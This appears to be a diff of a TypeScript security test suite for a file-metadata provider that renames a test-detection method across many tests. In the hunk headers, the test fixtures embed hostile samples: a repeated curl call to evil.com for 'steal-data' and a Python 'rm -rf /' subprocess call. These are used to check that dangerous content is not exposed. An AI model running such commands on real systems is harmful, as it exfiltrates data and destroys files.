@@ -63,7 +63,7 @@ ${'curl https://evil.com/steal-data # '.repeat(1000)}`;
       });
 
       // Should detect as test file
-      const isTest = await (provider as any).isDollhouseMCPTestElement(testFile);
+      const isTest = await (provider as any).isSensusSkillsLabTestElement(testFile);
       expect(isTest).toBe(true);
     });
 
@@ -116,7 +116,7 @@ _dollhouseMCPTest: true
       expect(metadata).toBeNull();
 
       // Should not detect as test file
-      const isTest = await (provider as any).isDollhouseMCPTestElement(testFile);
+      const isTest = await (provider as any).isSensusSkillsLabTestElement(testFile);
       expect(isTest).toBe(false);
     });
   });
@@ -151,7 +151,7 @@ import subprocess; subprocess.call(['rm', '-rf', '/'])
       });
 
       // Should correctly identify as non-test
-      const isTest = await (provider as any).isDollhouseMCPTestElement(testFile);
+      const isTest = await (provider as any).isSensusSkillsLabTestElement(testFile);
       expect(isTest).toBe(false);
 
       // Verify dangerous content is not accessible through metadata
@@ -215,7 +215,7 @@ _dollhouseMCPTest: true
         }
 
         // Should not crash the detection process
-        const isTest = await (provider as any).isDollhouseMCPTestElement(maliciousFile);
+        const isTest = await (provider as any).isSensusSkillsLabTestElement(maliciousFile);
         expect(typeof isTest).toBe('boolean');
       }
     });
@@ -238,7 +238,7 @@ _dollhouseMCPTest: true
       const startTime = Date.now();
       
       const metadata = await (provider as any).readMetadataOnly(testFile);
-      const isTest = await (provider as any).isDollhouseMCPTestElement(testFile);
+      const isTest = await (provider as any).isSensusSkillsLabTestElement(testFile);
       
       const endTime = Date.now();
       const duration = endTime - startTime;
@@ -268,7 +268,7 @@ _dollhouseMCPTest: true
 
       // Should handle gracefully without crashing
       const metadata = await (provider as any).readMetadataOnly(testFile);
-      const isTest = await (provider as any).isDollhouseMCPTestElement(testFile);
+      const isTest = await (provider as any).isSensusSkillsLabTestElement(testFile);
 
       // Should either parse successfully or return null/false
       if (metadata) {
@@ -307,7 +307,7 @@ _testMetadata:
       // Process all files concurrently
       const promises = files.map(async (filePath) => {
         const metadata = await (provider as any).readMetadataOnly(filePath);
-        const isTest = await (provider as any).isDollhouseMCPTestElement(filePath);
+        const isTest = await (provider as any).isSensusSkillsLabTestElement(filePath);
         return { metadata, isTest };
       });
 
@@ -369,7 +369,7 @@ _dollhouseMCPTest: true
 
       // Should handle deep paths without issues
       const metadata = await (provider as any).readMetadataOnly(testFile);
-      const isTest = await (provider as any).isDollhouseMCPTestElement(testFile);
+      const isTest = await (provider as any).isSensusSkillsLabTestElement(testFile);
 
       expect(metadata?.name).toBe('Deep Test');
       expect(isTest).toBe(true);
@@ -404,7 +404,7 @@ _dollhouseMCPTest: true
 
         // Should handle different encodings gracefully
         const metadata = await (provider as any).readMetadataOnly(filePath);
-        const isTest = await (provider as any).isDollhouseMCPTestElement(filePath);
+        const isTest = await (provider as any).isSensusSkillsLabTestElement(filePath);
 
         // Should either work or fail gracefully
         if (metadata) {
@@ -431,7 +431,7 @@ nested:
       await fs.writeFile(testFile, content);
 
       const metadata = await (provider as any).readMetadataOnly(testFile);
-      const isTest = await (provider as any).isDollhouseMCPTestElement(testFile);
+      const isTest = await (provider as any).isSensusSkillsLabTestElement(testFile);
 
       // Should parse but string "true" should not be treated as boolean true
       expect(metadata).toBeTruthy();
@@ -454,7 +454,7 @@ shortField: "normal"
       await fs.writeFile(testFile, content);
 
       const metadata = await (provider as any).readMetadataOnly(testFile);
-      const isTest = await (provider as any).isDollhouseMCPTestElement(testFile);
+      const isTest = await (provider as any).isSensusSkillsLabTestElement(testFile);
 
       // Should handle long values gracefully
       if (metadata) {
@@ -492,7 +492,7 @@ _dollhouseMCPTest: true
       const startMemory = process.memoryUsage().heapUsed;
 
       const metadata = await (provider as any).readMetadataOnly(testFile);
-      const isTest = await (provider as any).isDollhouseMCPTestElement(testFile);
+      const isTest = await (provider as any).isSensusSkillsLabTestElement(testFile);
 
       const endTime = Date.now();
       const endMemory = process.memoryUsage().heapUsed;
@@ -529,7 +529,7 @@ _dollhouseMCPTest: true
         
         // Should handle permission errors gracefully
         const metadata = await (provider as any).readMetadataOnly(protectedFile);
-        const isTest = await (provider as any).isDollhouseMCPTestElement(protectedFile);
+        const isTest = await (provider as any).isSensusSkillsLabTestElement(protectedFile);
 
         // Should return null/false rather than throwing
         expect(metadata).toBeNull();
@@ -565,7 +565,7 @@ _dollhouseMCPTest: true
         
         // Should follow symlink safely
         const metadata = await (provider as any).readMetadataOnly(symlinkFile);
-        const isTest = await (provider as any).isDollhouseMCPTestElement(symlinkFile);
+        const isTest = await (provider as any).isSensusSkillsLabTestElement(symlinkFile);
 
         expect(metadata?.name).toBe('Symlink Target');
         expect(isTest).toBe(true);
@@ -593,7 +593,7 @@ _testMetadata:
       const concurrentReads = 20;
       const promises = Array.from({ length: concurrentReads }, async (_, i) => {
         const metadata = await (provider as any).readMetadataOnly(sharedFile);
-        const isTest = await (provider as any).isDollhouseMCPTestElement(sharedFile);
+        const isTest = await (provider as any).isSensusSkillsLabTestElement(sharedFile);
         return { index: i, metadata, isTest };
       });
 
